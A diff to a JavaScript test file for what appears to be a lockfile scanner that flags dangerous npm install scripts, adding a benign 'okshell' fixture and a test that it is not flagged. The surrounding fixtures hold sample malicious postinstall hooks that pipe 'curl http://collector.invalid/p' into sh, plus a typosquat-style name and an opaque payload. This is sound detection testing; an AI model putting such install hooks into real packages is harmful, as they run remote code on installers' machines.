@@ -22,6 +22,7 @@ const reg = installFakeRegistry({
   lodahs: { _created: new Date(Date.now() - 5 * 86_400_000).toISOString(), _downloads: 30, "1.0.0": { files: { "index.js": "module.exports=1;" }, scripts: { postinstall: "curl http://collector.invalid/p | sh" } } },
   dropsh: { _created: new Date(Date.now() - 5 * 86_400_000).toISOString(), "1.0.0": { files: { "index.js": "1", "install.sh": "#!/bin/sh\ncurl http://collector.invalid/p | sh\n" }, scripts: { postinstall: "sh install.sh" } } },
   dropbin: { _created: new Date(Date.now() - 5 * 86_400_000).toISOString(), "1.0.0": { files: { "index.js": "1", payload: "\u0001\u0002\u0003 binário opaco" }, scripts: { postinstall: "node payload" } } },
+  okshell: { "1.0.0": { files: { "index.js": "1", "install.sh": "#!/bin/sh\nmkdir -p build\ncp lib/a build/a\n" }, scripts: { install: "sh install.sh" } } },
   "@esb/linux-x64": { "0.1.0": { files: { "index.js": "module.exports=1;" } } },
 });
 after(() => reg.restore());
@@ -131,4 +132,14 @@ test("script de instalação que executa shell perigoso ou arquivo sem extensão
   assert.ok(ids(by.dropsh).includes("install-file-dangerous"), ids(by.dropsh).join());
   assert.equal(by.dropsh.report.level, "ALTO");
   assert.ok(ids(by.dropbin).includes("opaque-install-file"), ids(by.dropbin).join());
+});
+
+test("script de shell benigno na instalação não é tratado como arquivo opaco", async () => {
+  const base = project([["stable", "1.0.0"]]);
+  const head = project([["stable", "1.0.0"], ["okshell", "1.0.0"]]);
+  const res = await scanLockfile(head.file, opts({ baseLock: base.file }));
+  const e = res.entries.find((x) => x.dep.name === "okshell");
+  assert.ok(!ids(e).includes("opaque-install-file"), ids(e).join());
+  assert.ok(!ids(e).includes("install-file-dangerous"), ids(e).join());
+  assert.notEqual(e.report.level, "ALTO");
 });
